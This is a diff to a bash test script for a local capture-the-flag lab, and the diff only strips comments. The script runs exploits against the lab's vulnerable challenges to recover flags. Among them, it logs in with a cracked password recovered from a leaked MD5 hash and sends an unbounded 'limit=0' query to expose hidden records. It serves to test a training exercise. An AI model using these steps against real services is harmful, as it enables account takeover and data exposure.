@@ -1,12 +1,10 @@
 #!/usr/bin/env bash
-# End-to-end test of the CTF: run each exploit, recover its flag, check it via /submit,
-# confirm a wrong flag is rejected, and confirm challenge isolation.
-B=${CTF_URL:-http://127.0.0.1:5001}   # set CTF_URL to test a copy on another port
+B=${CTF_URL:-http://127.0.0.1:5001}
 pass=0; fail=0
 ok(){ echo "  PASS: $1"; pass=$((pass+1)); }
 no(){ echo "  FAIL: $1"; fail=$((fail+1)); }
 grepflag(){ grep -o 'CTF{[0-9a-f]*}' | head -1; }
-check(){ # submit a flag, expect "Correct"
+check(){
   local f="$1"; local r; r=$(curl -s -X POST "$B/submit" --data-urlencode "flag=$f")
   echo "$r" | grep -q "Correct!" && ok "submit accepts $f" || no "submit rejected $f"
 }
@@ -27,7 +25,6 @@ echo "  recovered: $C3"; [ -n "$C3" ] && ok "c3 flag recovered" || no "c3 no fla
 echo "== Challenge 4: leaky profile + weak MD5 -> login"
 PROF=$(curl -sG "$B/c4/profile" --data-urlencode "username=isabella7")
 echo "  profile leaks: $(echo "$PROF" | grep -o 'password_md5[^,]*')"
-# "crack": md5(sunshine) is the leaked hash; log in with the cracked password to get the flag
 C4=$(curl -s -X POST "$B/c4/login" -H 'Content-Type: application/json' \
       -d '{"username":"isabella7","password":"sunshine"}' | grepflag)
 echo "  recovered: $C4"; [ -n "$C4" ] && ok "c4 flag recovered" || no "c4 no flag"; check "$C4"
@@ -35,7 +32,6 @@ echo "  recovered: $C4"; [ -n "$C4" ] && ok "c4 flag recovered" || no "c4 no fla
 echo "== Challenge 5: unbounded query reaches the buried order"
 C5=$(curl -sG "$B/c5/orders" --data-urlencode "limit=0" | grepflag)
 echo "  recovered: $C5"; [ -n "$C5" ] && ok "c5 flag recovered" || no "c5 no flag"; check "$C5"
-# and a bounded query should NOT reach it
 BOUND=$(curl -sG "$B/c5/orders" --data-urlencode "limit=20" | grepflag)
 [ -z "$BOUND" ] && ok "c5 bounded query hides the flag" || no "c5 bounded query leaked it"
 
